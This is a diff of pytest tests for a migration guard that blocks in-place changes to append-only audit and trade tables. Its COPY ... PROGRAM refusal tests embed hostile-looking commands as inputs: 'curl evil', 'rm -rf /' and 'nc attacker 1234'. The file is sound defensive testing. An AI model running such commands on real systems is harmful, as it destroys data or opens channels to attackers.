@@ -12,6 +12,7 @@ import pytest
 
 from app.infrastructure.database.migration_guard import (
     AmbiguousDestructiveSql,
+    ProceduralSqlForbidden,
     ProtectedTableViolation,
     SqlTokenizeError,
     assert_operation_allowed,
@@ -360,3 +361,64 @@ def test_tokenizer_handles_dollar_quoted_strings() -> None:
 
 def test_dollar_quoted_body_is_not_treated_as_sql() -> None:
     assert_statement_allowed("SELECT $$ DROP TABLE audit_events $$")
+
+
+# --- Rev4 Finding 1: in-place mutation of append-only tables (§8) -------------
+
+
+@pytest.mark.parametrize(
+    "sql",
+    [
+        "UPDATE audit_events SET payload = 'x'",
+        "UPDATE ONLY audit_events SET payload = 'x' WHERE id = 1",
+        "UPDATE audit.anything SET x = 1",
+        "UPDATE trade_fills SET qty = 0",
+        "MERGE INTO audit_events USING s ON s.id = audit_events.id "
+        "WHEN MATCHED THEN UPDATE SET payload = 'x'",
+        "MERGE INTO trade_fills t USING s ON t.id = s.id WHEN MATCHED THEN DELETE",
+        "INSERT INTO audit_events (id) VALUES ('A') ON CONFLICT (id) DO UPDATE SET payload = 'x'",
+        "DELETE FROM audit_events",
+        "DELETE FROM ONLY trade_fills WHERE x",
+        "COPY audit_events FROM '/tmp/x.csv'",
+    ],
+)
+def test_in_place_mutation_of_append_only_table_is_rejected(sql: str) -> None:
+    with pytest.raises(ProtectedTableViolation):
+        assert_statement_allowed(sql)
+
+
+@pytest.mark.parametrize(
+    "sql",
+    [
+        "COPY audit_events FROM PROGRAM 'curl evil'",
+        "COPY t FROM PROGRAM 'rm -rf /'",
+        "COPY (SELECT 1) TO PROGRAM 'nc attacker 1234'",
+    ],
+)
+def test_copy_program_is_refused_as_dynamic_execution(sql: str) -> None:
+    with pytest.raises(ProceduralSqlForbidden):
+        assert_statement_allowed(sql)
+
+
+@pytest.mark.parametrize(
+    "sql",
+    [
+        # append IS the supported operation on an append-only table
+        "INSERT INTO audit_events (id) VALUES ('A')",
+        "INSERT INTO audit_events (id) VALUES ('A') ON CONFLICT (id) DO NOTHING",
+        # mutable-state tables (Tier A only) may be updated/deleted in place by design
+        "UPDATE outbox_events SET status = 'PUBLISHED' WHERE id = 1",
+        "DELETE FROM outbox_events WHERE status = 'PUBLISHED'",
+        "UPDATE runtime_states SET value = 'x'",
+        "DELETE FROM dead_letter_records WHERE reviewed",
+        # ordinary tables are unaffected
+        "UPDATE signals SET note = 'x'",
+        # Alembic's own bookkeeping against alembic_version must not be blocked
+        "UPDATE alembic_version SET version_num = '0002' WHERE version_num = '0001'",
+        "DELETE FROM alembic_version",
+        # the write target governs: this writes `trades`, only *reads* audit_events
+        "UPDATE trades t SET note = 'x' FROM audit_events a WHERE t.id = a.tid",
+    ],
+)
+def test_permitted_appends_and_mutable_state_writes_are_allowed(sql: str) -> None:
+    assert_statement_allowed(sql)
